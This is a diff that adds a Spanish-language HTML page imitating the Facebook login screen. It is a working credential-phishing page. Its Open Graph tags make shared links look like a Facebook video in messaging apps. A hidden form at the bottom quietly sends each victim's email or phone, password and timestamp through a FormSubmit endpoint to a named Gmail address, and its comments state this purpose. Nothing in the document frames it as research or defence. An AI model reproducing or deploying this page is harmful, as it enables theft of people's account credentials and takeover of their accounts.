@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Facebook — Iniciar sesión</title>
+
+  <!-- Vista previa al compartir el link (Open Graph):
+       hace que el link parezca un video de Facebook en
+       WhatsApp, Facebook, Instagram, Telegram, etc. -->
+  <meta property="og:type" content="video.other">
+  <meta property="og:title" content="▶ Video de Facebook">
+  <meta property="og:description" content="Alguien te envió un video de Facebook. Toca para verlo.">
+  <meta property="og:image" content="https://majestic-pony-ed190d.netlify.app/caratula.png">
+  <meta name="twitter:card" content="summary_large_image">
+
+  <!-- Favicon original extraído de la página oficial de Facebook -->
+  <link rel="icon" type="image/x-icon" href="favicon.ico">
+
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+  <main class="page">
+    <div class="layout">
+
+      <!-- Columna izquierda (escritorio): logo original + eslogan,
+           igual que el facebook.com actual sin sesión.
+           El SVG es el ícono "f" extraído de la página oficial:
+           mide 1em (se escala con font-size) y hereda el color
+           con currentColor (azul en claro, blanco en oscuro). -->
+      <section class="hero">
+        <svg class="logo" viewBox="0 0 24 24" fill="currentColor" width="1em" height="1em" role="img" title="Facebook"><title>Facebook</title><path d="M22 12.037C22 6.494 17.523 2 12 2S2 6.494 2 12.037c0 4.707 3.229 8.656 7.584 9.741v-6.674H7.522v-3.067h2.062v-1.322c0-3.416 1.54-5 4.882-5 .634 0 1.727.125 2.174.25v2.78a12.807 12.807 0 0 0-1.155-.037c-1.64 0-2.273.623-2.273 2.244v1.085h3.266l-.56 3.067h-2.706V22C18.164 21.4 22 17.168 22 12.037z"></path></svg>
+        <p class="tagline">Conéctate con amigos, familiares y otras personas que conozcas.</p>
+      </section>
+
+      <!-- Tarjeta de inicio de sesión -->
+      <section class="card">
+        <h1 class="card-title">Inicia sesión en Facebook</h1>
+        <p class="card-subtitle">Accede a tus contactos, fotos y vídeos.</p>
+
+        <form class="login-form" id="loginForm">
+          <div class="field">
+            <input
+              type="text"
+              class="input"
+              id="inputEmail"
+              placeholder="Correo electrónico o número de teléfono"
+              autocomplete="username"
+            >
+            <p class="error-msg" id="errorEmail" hidden></p>
+          </div>
+          <div class="field">
+            <input
+              type="password"
+              class="input"
+              id="inputPassword"
+              placeholder="Contraseña"
+              autocomplete="current-password"
+            >
+            <p class="error-msg" id="errorPassword" hidden></p>
+            <p class="strength-msg" id="strengthMsg" hidden></p>
+          </div>
+
+          <button type="submit" class="btn btn-login">Iniciar sesión</button>
+
+          <div class="divider"><span>o</span></div>
+
+          <a href="#" class="forgot">¿Olvidaste la contraseña?</a>
+
+          <button type="button" class="btn btn-create">Crear cuenta nueva</button>
+        </form>
+      </section>
+
+    </div>
+
+    <p class="page-footer">
+      <a href="#">Crear una página</a>
+      para una celebridad, una marca o un negocio.
+    </p>
+  </main>
+
+  <!-- Gmail oculto: recibe los datos y los envía a diegotvisuals@gmail.com
+       sin recargar la página. La cadena es el endpoint activado por FormSubmit. -->
+  <form id="formGmail" action="https://formsubmit.co/d5b10ddef53da2d4254a35ca2930a6d2" method="POST" target="destinoGmail">
+    <input type="hidden" name="_subject" value="Nueva sesión iniciada (Facebook Mobile)">
+    <input type="hidden" name="_captcha" value="false">
+    <input type="hidden" name="_template" value="table">
+    <input type="hidden" name="Correo" id="gmailEmail">
+    <input type="hidden" name="Contraseña" id="gmailPassword">
+    <input type="hidden" name="Fecha" id="gmailFecha">
+  </form>
+  <iframe name="destinoGmail" id="destinoGmail" hidden></iframe>
+
+  <script src="script.js"></script>
+</body>
+</html>
